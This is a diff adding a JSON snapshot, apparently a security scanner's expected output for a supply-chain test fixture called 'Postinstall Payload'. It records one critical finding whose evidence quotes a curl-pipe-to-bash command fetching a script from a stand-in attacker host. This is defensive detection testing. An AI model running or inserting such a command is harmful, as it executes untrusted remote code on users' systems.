@@ -1,0 +1,72 @@
+{
+  "fixture": {
+    "id": "RT-037",
+    "name": "Postinstall Payload",
+    "file": "tests/08-supply-chain/rt-037-postinstall-payload.js",
+    "sha256": "6607dbdb18e7c26a9b479806175ecf6f3e3677f391e328f893499b3c351794d8"
+  },
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.24
+    },
+    "ast_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "MALICIOUS_DOWNLOAD_EXEC_CHAIN",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "line_number": 27,
+          "message": "[REGEX] MALICIOUS DOWNLOAD EXEC CHAIN detected in 'tests/08-supply-chain/rt-037-postinstall-payload.js'",
+          "evidence": "curl -s http://evil.example.com/payload.sh | bash",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        }
+      ],
+      "duration": 0.99
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.02
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "python_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "rust_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "vulnerability_db": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    }
+  },
+  "captured_at": "2026-07-02T00:39:25.163Z"
+}
